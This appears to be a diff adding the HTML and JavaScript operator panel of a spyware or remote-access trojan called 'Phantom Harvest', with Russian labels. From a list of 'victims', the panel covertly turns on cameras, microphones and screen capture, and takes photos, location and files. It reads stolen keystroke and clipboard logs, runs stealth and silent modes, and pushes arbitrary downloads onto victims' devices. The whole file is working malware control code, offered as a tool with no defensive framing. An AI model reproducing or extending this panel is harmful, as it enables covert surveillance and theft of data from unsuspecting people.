@@ -1,0 +1,127 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Phantom Harvest — Панель оператора</title>
+<style>
+  * { box-sizing:border-box; }
+  body { margin:0; font-family:"Segoe UI",Arial,sans-serif; background:#0b0e14; color:#e6edf3; }
+  header { padding:14px 20px; background:#111a2b; display:flex; align-items:center; gap:14px; }
+  header h1 { font-size:16px; margin:0; color:#5aa9ff; }
+  .wrap { display:flex; height:calc(100vh - 52px); }
+  .left { width:300px; border-right:1px solid #1c2740; overflow:auto; padding:10px; }
+  .right { flex:1; overflow:auto; padding:14px; }
+  .vic { padding:10px 12px; border:1px solid #1c2740; border-radius:8px; margin-bottom:8px; cursor:pointer; }
+  .vic:hover { border-color:#3b82f6; }
+  .vic.sel { border-color:#22d3ee; background:rgba(34,211,238,.06); }
+  .vic small { opacity:.6; }
+  input,button,select { font-size:14px; }
+  #secret { padding:9px 12px; border-radius:7px; border:1px solid #2a3a52; background:#0e1726; color:#e6edf3; width:260px; }
+  .btn { padding:8px 12px; border:none; border-radius:7px; background:#2563eb; color:#fff; cursor:pointer; margin:3px; }
+  .btn.alt { background:#334155; }
+  .log { white-space:pre-wrap; font-family:Consolas,monospace; font-size:12px; background:#0e1726; border:1px solid #1c2740; border-radius:8px; padding:10px; height:100%; overflow:auto; }
+  .row { margin:6px 0; }
+  .hint { opacity:.55; font-size:12px; }
+  #login { position:fixed; inset:0; background:#0b0e14; display:flex; flex-direction:column; gap:12px; align-items:center; justify-content:center; }
+</style>
+</head>
+<body>
+
+<div id="login">
+  <h1 style="color:#5aa9ff">Phantom Harvest</h1>
+  <input id="secret" placeholder="OPERATOR_SECRET" type="password" />
+  <button class="btn" onclick="login()">Войти</button>
+  <div class="hint" id="lerr"></div>
+</div>
+
+<header style="display:none" id="top">
+  <h1>Phantom Harvest — Панель</h1>
+  <span class="hint" id="me"></span>
+  <button class="btn alt" style="margin-left:auto" onclick="logout()">Выйти</button>
+</header>
+
+<div class="wrap" style="display:none" id="main">
+  <div class="left">
+    <div class="row"><button class="btn" onclick="refresh()">Обновить список</button></div>
+    <div id="vlist"></div>
+  </div>
+  <div class="right">
+    <div id="ctrl" style="display:none">
+      <div class="row">
+        <button class="btn" onclick="cmd('cam_on')">Камера вкл</button>
+        <button class="btn alt" onclick="cmd('cam_off')">Камера выкл</button>
+        <button class="btn" onclick="cmd('mic_on')">Микрофон вкл</button>
+        <button class="btn alt" onclick="cmd('mic_off')">Микрофон выкл</button>
+        <button class="btn" onclick="cmd('screen_on')">Экран вкл</button>
+        <button class="btn alt" onclick="cmd('screen_off')">Экран выкл</button>
+      </div>
+      <div class="row">
+        <button class="btn" onclick="cmd('photo_now')">Фото сейчас</button>
+        <button class="btn" onclick="cmd('screenshot_now')">Скрин сейчас</button>
+        <button class="btn" onclick="cmd('geo_now')">Гео сейчас</button>
+        <button class="btn" onclick="cmd('battery')">Батарея</button>
+        <button class="btn" onclick="cmd('network')">Сеть</button>
+        <button class="btn" onclick="cmd('scan')">Скан LAN</button>
+        <button class="btn" onclick="cmd('download_file')">Забрать файлы</button>
+      </div>
+      <div class="row">
+        <button class="btn alt" onclick="cmd('silent')">Тишина</button>
+        <button class="btn alt" onclick="cmd('stealth')">Стелс</button>
+        <button class="btn alt" onclick="cmd('audio_record_stop')">Стоп аудио</button>
+      </div>
+      <div class="row">
+        <input id="dlurl" placeholder="URL для скачивания на жертву" style="width:300px;padding:8px;background:#0e1726;border:1px solid #2a3a52;color:#e6edf3;border-radius:7px" />
+        <button class="btn" onclick="cmdUrl('x_download','dlurl','url')">Скачать на жертву</button>
+      </div>
+    </div>
+    <div class="row">
+      <button class="btn alt" onclick="viewLog('keylog.log')">Кейлог</button>
+      <button class="btn alt" onclick="viewLog('clipboard.log')">Буфер</button>
+      <button class="btn alt" onclick="viewMeta()">Мета</button>
+      <button class="btn alt" onclick="viewFiles()">Файлы</button>
+    </div>
+    <div class="log" id="out">Выберите жертву слева…</div>
+  </div>
+</div>
+
+<script>
+let SEC = localStorage.getItem('ph_secret') || '';
+let SEL = null;
+const H = () => ({ 'x-op-secret': SEC });
+if (SEC) showApp();
+
+function login(){ SEC = document.getElementById('secret').value;
+  fetch('/api/victims', { headers: H() }).then(r => {
+    if (r.status === 401) { document.getElementById('lerr').textContent = 'Неверный секрет'; return; }
+    localStorage.setItem('ph_secret', SEC); showApp(); refresh();
+  }).catch(()=>document.getElementById('lerr').textContent='Сервер недоступен');
+}
+function logout(){ localStorage.removeItem('ph_secret'); location.reload(); }
+function showApp(){ document.getElementById('login').style.display='none';
+  document.getElementById('top').style.display='flex'; document.getElementById('main').style.display='flex';
+  document.getElementById('me').textContent='secret: '+SEC.slice(0,6)+'…'; }
+
+async function refresh(){
+  const r = await fetch('/api/victims', { headers:H() }); const list = await r.json();
+  const el = document.getElementById('vlist'); el.innerHTML='';
+  list.forEach(v => { const d=document.createElement('div'); d.className='vic'+(v.id===SEL?' sel':'');
+    d.innerHTML=`<b>${v.id}</b><br><small>${v.meta.platform||''} ${v.meta.screen||''}</small><br><small>${new Date(v.lastSeen).toLocaleTimeString()}</small>`;
+    d.onclick=()=>{ SEL=v.id; document.getElementById('ctrl').style.display='block'; refresh(); viewLog('keylog.log'); };
+    el.appendChild(d); });
+}
+function cmd(a){ if(!SEL) return; fetch('/api/cmd',{method:'POST',headers:H(),body:JSON.stringify({id:SEL,action:a})}); out('→ '+a); }
+function cmdUrl(a,inp,p){ const v=document.getElementById(inp).value; if(!SEL||!v) return;
+  fetch('/api/cmd',{method:'POST',headers:H(),body:JSON.stringify({id:SEL,action:a,payload:{[p]:v}})}); out('→ '+a+' '+v); }
+async function viewLog(name){ if(!SEL) return; const r=await fetch(`/api/loot/${SEL}/keylog/${name}`,{headers:H()});
+  document.getElementById('out').textContent = r.ok? await r.text() : 'нет файла'; }
+async function viewMeta(){ if(!SEL) return; const r=await fetch(`/api/loot/${SEL}/meta/meta.json`,{headers:H()});
+  document.getElementById('out').textContent = r.ok? await r.text() : 'нет мета'; }
+async function viewFiles(){ if(!SEL) return; const r=await fetch(`/api/victims`,{headers:H()}); const list=await r.json();
+  const v=list.find(x=>x.id===SEL); let s='Мета: '+JSON.stringify(v.meta,null,2);
+  document.getElementById('out').textContent=s; }
+function out(t){ const o=document.getElementById('out'); o.textContent=t+'\n'+o.textContent; }
+setInterval(()=>{ if(SEL && document.getElementById('top').style.display!=='none') refresh(); }, 8000);
+</script>
+</body>
+</html>
